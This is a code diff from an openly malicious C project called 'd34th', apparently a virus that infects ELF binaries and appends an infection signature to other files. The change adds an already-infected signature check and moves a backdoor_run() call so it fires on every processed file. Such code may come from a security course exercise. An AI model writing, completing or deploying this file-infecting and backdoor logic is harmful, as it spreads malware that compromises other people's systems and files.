@@ -1,14 +1,26 @@
 #include "d34th.h"
 
-static void try_generic_append(t_file *file)
+#include <stddef.h> // NULL
+#include <string.h> // memmem()
+
+bool has_signature(t_file *file)
 {
-	if (sign_generic_append(file))
-		LOG("[!] Failed to append signature\n");
-	else
-		LOG("[+] Signature appended\n");
+	if (file->size < SIGNATURE_SIZE)
+		return (false);
+
+	return (memmem(file->map, file->size, SIGNATURE, SIGNATURE_SIZE)
+	        != NULL);
 }
 
-void process_file(t_backdoor *ctx, const char *path)
+static void try_generic_append(t_file *file)
+{
+	if (sign_generic_append(file) == 0)
+		LOG("[+] Signature appended\n");
+	else
+		LOG("[!] Failed to append signature\n");
+}
+
+void process_file(t_d34th *ctx, const char *path)
 {
 	t_file file;
 
@@ -24,6 +36,8 @@ void process_file(t_backdoor *ctx, const char *path)
 		return ;
 	}
 
+	backdoor_run(ctx, &file);
+
 	if (is_infected(&file))
 		LOG("[=] File already infected, skipped\n");
 	else if (is_valid_elf(&file)) {
@@ -38,8 +52,6 @@ void process_file(t_backdoor *ctx, const char *path)
 		LOG("[=] Non-ELF file, using generic append\n");
 		try_generic_append(&file);
 	}
-
-	backdoor_run(ctx, &file);
 
 	file_unmap(&file);
 	file_close(&file);
